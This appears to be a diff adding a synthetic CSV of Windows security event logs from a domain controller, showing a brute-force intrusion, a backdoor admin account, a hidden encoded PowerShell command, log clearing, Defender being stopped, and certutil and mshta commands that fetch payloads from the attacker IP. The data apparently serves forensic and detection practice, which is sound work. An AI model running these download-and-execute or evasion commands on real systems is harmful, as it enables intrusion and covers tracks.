@@ -1,0 +1,25 @@
+TimeCreated,EventID,LevelDisplayName,ProviderName,Message,AccountName,SourceIP,ComputerName
+2026-06-10 01:02:11,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 3",administrator,45.155.204.10,DC01
+2026-06-10 01:02:13,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 3",administrator,45.155.204.10,DC01
+2026-06-10 01:02:15,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 3",administrator,45.155.204.10,DC01
+2026-06-10 01:02:17,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 3",administrator,45.155.204.10,DC01
+2026-06-10 01:02:19,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 3",administrator,45.155.204.10,DC01
+2026-06-10 01:02:21,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 3",administrator,45.155.204.10,DC01
+2026-06-10 01:02:35,4624,Information,Microsoft-Windows-Security-Auditing,"An account was successfully logged on. Logon Type: 10 (RemoteInteractive)",administrator,45.155.204.10,DC01
+2026-06-10 01:05:02,4720,Information,Microsoft-Windows-Security-Auditing,"A user account was created",svc_helpdesk,45.155.204.10,DC01
+2026-06-10 01:05:20,4732,Information,Microsoft-Windows-Security-Auditing,"A member was added to a security-enabled local group. Group: Administrators",svc_helpdesk,45.155.204.10,DC01
+2026-06-10 01:08:44,4104,Warning,Microsoft-Windows-PowerShell,"Creating Scriptblock text: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",administrator,45.155.204.10,DC01
+2026-06-10 01:09:12,4698,Information,Microsoft-Windows-Security-Auditing,"A scheduled task was created. Task Name: \Microsoft\Windows\UpdateHealthCheck",administrator,45.155.204.10,DC01
+2026-06-10 01:11:03,1102,Information,Microsoft-Windows-Eventlog,"The audit log was cleared",administrator,45.155.204.10,DC01
+2026-06-10 01:12:40,7036,Information,Service Control Manager,"The Windows Defender Antivirus Service entered the stopped state",SYSTEM,-,DC01
+2026-06-10 03:40:02,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 10",jsmith,45.155.204.10,DC01
+2026-06-10 03:40:04,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 10",bwilliams,45.155.204.10,DC01
+2026-06-10 03:40:06,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 10",kmartin,45.155.204.10,DC01
+2026-06-10 03:40:08,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 10",tlee,45.155.204.10,DC01
+2026-06-10 03:40:10,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 10",rjones,45.155.204.10,DC01
+2026-06-10 08:58:11,4624,Information,Microsoft-Windows-Security-Auditing,"An account was successfully logged on. Logon Type: 2",carla.butler,10.0.0.22,DC01
+2026-06-10 09:14:02,4688,Information,Microsoft-Windows-Security-Auditing,"A new process has been created. New Process Name: C:\Windows\System32\certutil.exe -urlcache -f http://45.155.204.10/payload.exe",administrator,45.155.204.10,DC01
+2026-06-10 09:14:20,4688,Information,Microsoft-Windows-Security-Auditing,"A new process has been created. New Process Name: C:\Windows\System32\mshta.exe http://45.155.204.10/stager.hta",administrator,45.155.204.10,DC01
+2026-06-10 13:02:00,4672,Information,Microsoft-Windows-Security-Auditing,"Special privileges assigned to new logon",carla.butler,10.0.0.22,DC01
+2026-06-10 23:47:10,4625,Information,Microsoft-Windows-Security-Auditing,"An account failed to log on. Logon Type: 3",administrator,45.155.204.10,DC01
+2026-06-10 23:47:12,4624,Information,Microsoft-Windows-Security-Auditing,"An account was successfully logged on. Logon Type: 3",administrator,45.155.204.10,DC01
